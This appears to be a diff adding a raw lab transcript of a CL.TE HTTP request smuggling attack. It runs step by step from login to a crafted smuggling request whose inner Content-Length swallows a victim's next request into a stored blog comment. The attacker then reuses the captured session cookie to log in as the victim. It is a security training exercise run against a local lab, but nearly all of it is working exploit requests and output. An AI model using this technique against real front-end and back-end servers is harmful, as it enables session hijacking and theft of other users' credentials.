@@ -1,0 +1,59 @@
+HTTP request smuggling (CL.TE) -> capture other users' requests — raw transcript (local lab)
+
+  frontend :3400 (CL-only proxy) -> backend :3001 (TE-aware)
+  accounts: wiener/peter ; victim session cookie = capture-victim (user carlos)
+
+--- STEP 1: login + grab CSRF (attacker wiener) ---
+POST /login (wiener/peter) -> 302 Set-Cookie: session=...
+GET  /post?postId=1 (with session) -> csrf=VKggLm7uaLlXbHWTzL7IwtDqRd8V5wjs
+
+--- STEP 2: baseline comment POST works (comment param LAST) ---
+POST /post/comment (csrf, postId=2, name, email, website, comment=baseline)
+-> 302 Found
+
+--- STEP 3: smuggling POST (inner CL larger than the real body) ---
+POST / HTTP/1.1
+Host: academy.lvh.me:3400
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 284          <- front-end frames by CL
+Transfer-Encoding: chunked   <- back-end frames by TE
+
+0
+
+POST /post/comment HTTP/1.1
+Host: academy.lvh.me:3400
+Content-Type: application/x-www-form-urlencoded
+Cookie: session=<wiener-sid>
+Content-Length: 379          <- 179 real + 200 extra
+
+csrf=<wiener-csrf>&postId=5&name=Carlos+Montoya&email=carlos@normal-user.net&website=&comment=test
+   (the 200 missing bytes are read from the NEXT request on this connection)
+
+--- STEP 4: the victim's browser posts a comment (separate connection) ---
+POST /post/comment HTTP/1.1
+Host: academy.lvh.me:3400
+Content-Type: application/x-www-form-urlencoded
+Cookie: session=capture-victim
+X-Forwarded-For: 10.0.0.7
+Content-Length: 163
+
+csrf=victim-c...                  <- the first ~200 bytes become comment body
+
+--- STEP 5: view the blog post -> captured request stored as a comment ---
+GET /post?postId=5 (try 1) -> 404 (back-end still desynced; the real lab says
+                                 repeat the attack a few times)
+GET /post?postId=5 (try 2) -> 200 OK; 1 comment; captured=True
+
+=== CAPTURED COMMENT ===
+testPOST /post/comment HTTP/1.1
+Host: academy.lvh.me:3400
+Content-Type: application/x-www-form-urlencoded
+Cookie: session=capture-victim
+X-Forwarded-For: 10.0.0.7
+Content-Length: 163
+
+csrf=victim-c...
+
+--- STEP 6: use the victim's cookie ---
+GET /my-account  Cookie: session=capture-victim
+-> 200 OK; logged in as: carlos  [solved]
